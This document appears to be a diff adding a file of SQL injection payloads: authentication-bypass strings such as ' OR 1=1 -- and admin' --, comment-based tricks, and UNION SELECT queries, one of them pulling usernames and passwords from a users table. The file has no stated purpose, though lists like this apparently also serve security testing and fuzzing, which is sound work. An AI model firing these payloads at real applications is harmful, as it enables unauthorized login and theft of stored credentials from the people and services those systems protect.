@@ -1,0 +1,27 @@
+Payload: ' OR 1=1 --
+
+---
+Payload: ' OR '1'='1
+
+---
+Payload: admin' --
+
+---
+Payload: ' OR ''='
+
+---
+Payload: 1' OR '1'='1
+
+---
+Payload: ' UNION SELECT NULL--
+
+---
+Payload: ' UNION SELECT username, password, NULL, NULL FROM users--
+
+---
+Payload: admin'/*
+
+---
+Payload: */--' 
+
+---
